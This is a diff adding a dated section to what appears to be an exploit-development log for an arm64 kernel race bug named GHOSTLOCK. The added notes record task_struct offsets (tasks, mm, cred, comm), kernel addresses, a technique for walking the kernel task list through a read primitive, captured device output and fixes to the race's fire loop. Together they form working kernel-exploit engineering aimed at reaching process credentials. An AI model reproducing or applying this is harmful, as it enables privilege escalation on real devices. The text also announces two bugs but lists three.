@@ -1596,3 +1596,42 @@ First read-chain run was invalidated by a `slide=0` measurement taken
 while the device was still coming up (perf returned the link address
 itself). The harness must sanity-check the slide before firing; a slide
 of 0 is legal but must be cross-checked (e.g. pstore `Kernel Offset`).
+
+## Read chain: first working walk (2026-11-09)
+
+Shipped-binary offsets recovered by disassembly (not the pahole dump, which
+is from the vendor build and is off by +0x40 for these fields):
+
+| field | offset | evidence |
+| --- | --- | --- |
+| `task_struct.tasks` | 0x540 | `show_state_filter`: `ldr x21,[init_task,#0x540]`, `sub x8,x21,#0x540` |
+| `task_struct.mm` | 0x590 | `get_task_mm`: `ldr x20,[x21,#0x590]` |
+| `task_struct.cred` | 0x7f8 | `__arm64_sys_getuid`: `ldr x8,[current,#0x7f8]`, uid at +4 |
+| `task_struct.comm` | 0x800 | `__set_task_comm`: `add x0,x20,#0x800`; `sched_show_task` |
+| `init_task` | 0xffffff800ac2f980 | `show_state_filter` adrp/add |
+| `memstart_addr` | 0xffffff800a4c04c0 | symbol table |
+
+`GHOSTLOCK_CHAIN=1` walks `init_task.tasks` and matches the *comm* (the
+exploit sets its main task to `glx9z3q` via `prctl(PR_SET_NAME)`, the
+forked race child to `glxchild`), because there is no reliable direct
+`p->pid` field in this build (`__task_pid_nr_ns` goes through
+`thread_pid` at 0x6a8).
+
+Observed walk on device:
+
+```
+CHAIN step=0 task=ffffffc0103a8000 val=ffffffc0103a8540   (next task node)
+CHAIN step=1 task=ffffffc0103a8000 val=2f72650074696e69   ("init")
+CHAIN step=0 task=ffffffc0103a8f40 val=ffffffc0103a9480
+CHAIN step=1 task=ffffffc0103a8f40 val=646461657268746b   ("kthreadd")
+```
+
+Two systematic bugs found and fixed in the fire loop:
+- `sched_nice = 5 + fire_index` hits 10 at the 6th fire, making
+  `task->prio == 130` equal the planted `waiter->prio` and
+  `rt_mutex_adjust_pi` early-returns; nice now alternates 5/6.
+- the per-fire mirror page index runs past the zeroed `.bss` gap
+  (~5 MB); it is now taken modulo 512.
+- a fire that misses leaves the boot_id data slot on the previous
+  address, so an exactly repeated readback is treated as a miss and the
+  same step is retried (up to 4 times).
